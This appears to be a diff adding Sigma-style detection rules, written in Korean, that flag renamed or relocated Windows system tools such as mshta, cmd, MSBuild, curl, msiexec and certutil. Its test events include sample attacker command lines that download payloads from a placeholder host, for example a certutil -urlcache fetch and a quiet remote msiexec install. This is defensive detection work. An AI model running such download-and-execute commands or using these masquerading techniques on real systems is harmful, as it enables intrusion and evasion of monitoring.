+    title: 이름을 바꾼 mshta 실행
+    description: 파일 내부 정보로는 HTA 실행기 mshta 인데 다른 이름으로 실행됐다. 스크립트 실행 감시를 피하려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: MSHTA.EXE
+      filter:
+        Image|endswith: '\mshta.exe'
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Temp\update.exe', OriginalFileName: MSHTA.EXE, CommandLine: 'update.exe https://x.example.com/a.hta'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\SysWOW64\mshta.exe', OriginalFileName: MSHTA.EXE, CommandLine: 'mshta.exe C:\Tools\menu.hta'}}
+
+  - key: lbe-renamed-script-host
+    title: 이름을 바꾼 wscript/cscript 실행
+    description: 파일 내부 정보로는 스크립트 실행기(wscript/cscript)인데 다른 이름으로 실행됐다. 악성 VBS/JS 실행을 숨기려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: ['wscript.exe', 'cscript.exe']
+      filter:
+        Image|endswith: ['\wscript.exe', '\cscript.exe']
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\winhelp.exe', OriginalFileName: wscript.exe, CommandLine: 'winhelp.exe C:\ProgramData\a.vbs'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\wscript.exe', OriginalFileName: wscript.exe, CommandLine: 'wscript.exe C:\Scripts\a.vbs'}}
+
+  - key: lbe-renamed-cmd
+    title: 이름을 바꾼 명령 프롬프트(cmd) 실행
+    description: 파일 내부 정보로는 cmd.exe 인데 다른 이름으로 실행됐다. 명령창 실행 감시를 피하려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: Cmd.Exe
+      filter:
+        Image|endswith: '\cmd.exe'
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\svch.exe', OriginalFileName: Cmd.Exe, CommandLine: 'svch.exe /c whoami'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\cmd.exe', OriginalFileName: Cmd.Exe, CommandLine: 'cmd.exe /c dir'}}
+
+  - key: lbe-renamed-msbuild-dotnet-tools
+    title: 이름을 바꾼 .NET 실행 도구(MSBuild·InstallUtil·RegAsm·RegSvcs)
+    description: 파일 내부 정보로는 MSBuild·InstallUtil·RegAsm·RegSvcs 인데 다른 이름으로 실행됐다. 대리 실행 도구 사용을 숨기려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: ['MSBuild.exe', 'InstallUtil.exe', 'RegAsm.exe', 'RegSvcs.exe']
+      filter:
+        Image|endswith: ['\MSBuild.exe', '\InstallUtil.exe', '\RegAsm.exe', '\RegSvcs.exe']
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\kim\AppData\Local\Temp\vshost.exe', OriginalFileName: MSBuild.exe, CommandLine: 'vshost.exe C:\Users\kim\AppData\Local\Temp\a.xml'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe', OriginalFileName: MSBuild.exe, CommandLine: 'MSBuild.exe a.sln'}}
+
+  - key: lbe-renamed-download-tools
+    title: 이름을 바꾼 다운로드 도구(bitsadmin·curl·wmic) 실행
+    description: 파일 내부 정보로는 bitsadmin·curl·wmic 인데 다른 이름으로 실행됐다. 다운로드·실행 도구 사용을 숨기려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: ['bitsadmin.exe', 'curl.exe', 'wmic.exe']
+      filter:
+        Image|endswith: ['\bitsadmin.exe', '\curl.exe', '\wmic.exe']
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\ProgramData\c.exe', OriginalFileName: curl.exe, CommandLine: 'c.exe -o a.exe https://x.example.com/a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\curl.exe', OriginalFileName: curl.exe, CommandLine: 'curl -I https://www.example.com'}}
+
+  - key: lbe-renamed-msiexec
+    title: 이름을 바꾼 msiexec 실행
+    description: 파일 내부 정보로는 Windows Installer(msiexec)인데 다른 이름으로 실행됐다. 원격 설치·DLL 실행을 숨기려는 시도다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.003]
+    detection:
+      sel:
+        OriginalFileName: msiexec.exe
+      filter:
+        Image|endswith: '\msiexec.exe'
+      condition: sel and not filter
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\inst.exe', OriginalFileName: msiexec.exe, CommandLine: 'inst.exe /q /i http://x.example.com/a.msi'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\msiexec.exe', OriginalFileName: msiexec.exe, CommandLine: 'msiexec /i a.msi'}}
+
+  - key: lbe-lolbin-copy-outside-system
+    title: 시스템 도구의 복사본을 다른 폴더에서 실행
+    description: certutil·mshta·rundll32·regsvr32·wscript·cscript 가 원래 위치(System32/SysWOW64)가 아닌 곳에서 실행됐다. 감시를 피하려고 시스템 도구를 다른 폴더로 복사해 실행하는 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.005]
+    detection:
+      sel:
+        Image|endswith: ['\certutil.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\wscript.exe', '\cscript.exe', '\bitsadmin.exe', '\cmstp.exe', '\odbcconf.exe', '\msiexec.exe']
+      filter_sys:
+        Image|startswith: ['C:\Windows\System32\', 'C:\Windows\SysWOW64\', 'C:\Windows\WinSxS\', 'C:\Windows\servicing\', 'C:\$WINDOWS.~BT\', 'C:\Windows\SystemTemp\']
+      condition: sel and not filter_sys
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Users\Public\certutil.exe', CommandLine: 'certutil.exe -urlcache -f http://x.example.com/a a'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\SysWOW64\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL'}}
